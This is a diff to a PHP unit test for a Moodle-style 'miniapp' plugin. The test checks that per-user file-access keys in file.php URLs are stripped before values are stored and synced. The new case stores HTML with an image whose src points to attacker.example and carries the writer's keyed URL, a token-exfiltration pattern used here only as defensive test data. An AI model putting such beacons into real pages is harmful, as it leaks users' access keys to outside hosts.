@@ -132,7 +132,8 @@ final class sync_test extends \advanced_testcase {
     }
 
     /**
-     * A URL of file.php in a value is stored without the key of the writer, and every reader gets it with their own key
+     * A URL of file.php that starts a value is stored without the key of the writer, and every reader gets it with
+     * their own key; elsewhere in a value, such as in the query of a URL of another site, it keeps no key at all
      */
     public function test_urls_in_values(): void {
         global $CFG, $DB;
@@ -141,7 +142,8 @@ final class sync_test extends \advanced_testcase {
         $course = $this->getDataGenerator()->create_course();
         $writer = $this->getDataGenerator()->create_and_enrol($course, 'student');
         $reader = $this->getDataGenerator()->create_and_enrol($course, 'student');
-        $config = '{"collections": [{"id": "posts", "fields": {"h": {"type": "html"}}, "visible": ["h"]}]}';
+        $config = '{"collections": [{"id": "posts", "fields": {"t": {"type": "text"}, "h": {"type": "html"}},
+            "visible": ["t", "h"]}]}';
         $record = $this->getDataGenerator()->create_module('miniapp', ['course' => $course->id,
             'backend' => 'collaboration', 'backendconfig' => $config]);
         $miniapp = $DB->get_record('miniapp', ['id' => $record->id]);
@@ -150,20 +152,19 @@ final class sync_test extends \advanced_testcase {
 
         $this->setUser($writer);
         $writerkey = \mod_miniapp\app_files::get_key($cm);
-        $html = '<p><img src="' . $base . $writerkey . '/user/' . $writer->id . '/f1" alt="me" /></p>';
+        $path = '/user/' . $writer->id . '/f1';
+        $html = '<p><img src="https://attacker.example/?u=' . $base . $writerkey . $path . '" alt="me" /></p>';
         $results = backend::create($miniapp)->handle_calls($cm, constants::VIEW_STUDENT, [['action' => 'write',
-            'data' => ['collection' => 'posts', 'values' => ['h' => $html]]]]);
+            'data' => ['collection' => 'posts', 'values' => ['t' => $base . $writerkey . $path, 'h' => $html]]]]);
         $this->assertArrayHasKey('result', $results[0]);
         $stored = json_decode($DB->get_field('miniapp_item', 'data', ['collection' => 'posts']), true);
-        $this->assertSame('<p><img src="@@FILEURL@@/user/' . $writer->id . '/f1" alt="me" /></p>', $stored['h']);
+        $nokey = '<p><img src="https://attacker.example/?u=' . $base . 'nokey' . $path . '" alt="me" /></p>';
+        $this->assertSame(['t' => '@@FILEURL@@' . $path, 'h' => $nokey], $stored);
 
         $this->setUser($reader);
         $readerkey = \mod_miniapp\app_files::get_key($cm);
         $changes = self::sync($cm->id, 0, 0);
-        $this->assertSame(
-            '<p><img src="' . $base . $readerkey . '/user/' . $writer->id . '/f1" alt="me" /></p>',
-            $changes['items']['posts'][0]['values']['h']
-        );
+        $this->assertSame(['t' => $base . $readerkey . $path, 'h' => $nokey], $changes['items']['posts'][0]['values']);
     }
 
     /**
